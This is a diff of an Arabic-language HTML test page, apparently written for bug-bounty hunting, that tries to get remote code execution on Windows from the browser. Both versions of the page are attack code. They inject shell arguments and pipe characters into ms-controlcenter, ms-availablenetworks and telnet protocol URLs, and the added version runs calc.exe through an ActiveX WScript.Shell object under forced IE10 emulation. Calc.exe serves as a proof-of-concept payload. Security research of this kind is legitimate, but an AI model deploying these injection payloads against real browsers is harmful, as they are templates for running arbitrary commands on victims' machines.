@@ -1,31 +1,57 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>Bounty Hunting - Protocol Injection</title>
+    <title>Protocol & ActiveX Lab</title>
+    <meta http-equiv="X-UA-Compatible" content="IE=EmulateIE10">
     <style>
-        body { background: #050505; color: #00ff41; font-family: 'Consolas', monospace; text-align: center; padding: 50px; }
-        .btn { padding: 15px 30px; margin: 10px; background: #222; color: #00ff41; border: 1px solid #00ff41; cursor: pointer; width: 450px; transition: 0.3s; }
-        .btn:hover { background: #00ff41; color: #000; box-shadow: 0 0 15px #00ff41; }
-        h2 { color: #ff00ff; }
+        body { background: #000; color: #0f0; font-family: monospace; text-align: center; padding-top: 50px; }
+        .box { border: 2px solid #0f0; padding: 20px; display: inline-block; background: #111; }
+        button { background: red; color: white; padding: 15px; border: none; cursor: pointer; font-weight: bold; margin: 5px; }
     </style>
 </head>
 <body>
-    <h2>إثبات ثغرة التحكم في النظام (RCE Attempt)</h2>
-    <p>بما أن البروتوكولات تعمل، سنجرب الآن "كسر" سطر الأوامر:</p>
-    
-    <button class="btn" onclick="run('ms-controlcenter:test%22%20--shell%20calc.exe%20%22')">1. حقن Shell Argument (Calc)</button>
-    
-    <button class="btn" onclick="run('ms-availablenetworks:test' + ' '.repeat(50) + '|| calc.exe')">2. حقن Pipe عبر المسافات</button>
-    
-    <button class="btn" onclick="run('telnet://127.0.0.1%20&%20calc.exe')">3. حقن Telnet Command</button>
 
-    <script>
-        function run(url) {
-            console.log("🚀 محاولة الحقن عبر: " + url);
-            // بنجرب نفتحها في صفحة جديدة عشان لو النظام هنج المتصفح ميفصلش
-            window.open(url, '_blank');
+<div class="box">
+    <h1>مختبر الاختراق المدمج (Bounty Hunter)</h1>
+    <p>الكود ده بيجرب يفتح الآلة الحاسبة بكل الطرق اللي لقيناها في جهازك</p>
+
+    <button onclick="tryActiveX()">تشغيل عبر ActiveX (القديمة)</button>
+    <br>
+
+    <button onclick="tryProtocols()">تشغيل عبر البروتوكولات (الجديدة)</button>
+</div>
+
+<script>
+    // 1. تجربة الـ ActiveX (بتاعة الكود اللي أنت بعته)
+    function tryActiveX() {
+        try {
+            // محاولة التشغيل المباشر
+            var shell = new ActiveXObject("WScript.Shell");
+            shell.Run("calc.exe");
+            alert("مبروك! الـ ActiveX اشتغل.");
+        } catch (e) {
+            alert("الـ ActiveX محمي أو المتصفح رفضه. جرب تشغيل الصفحة في IE Mode.");
         }
-    </script>
+    }
+
+    // 2. تجربة البروتوكولات اللي لقيناها في رادار جهازك
+    function tryProtocols() {
+        // بنجرب الـ 3 دول لأنهم الأقوى في قائمتك
+        const targets = [
+            'ms-controlcenter:url=calc.exe',
+            'ms-availablenetworks:C:\\Windows\\System32\\calc.exe',
+            'telnet://127.0.0.1%20&%20calc.exe'
+        ];
+
+        targets.forEach((url, index) => {
+            setTimeout(() => {
+                console.log("جاري تجربة: " + url);
+                window.location.href = url;
+            }, index * 2000); // فاصل زمني عشان المتصفح ميهنجش
+        });
+    }
+</script>
+
 </body>
 </html>
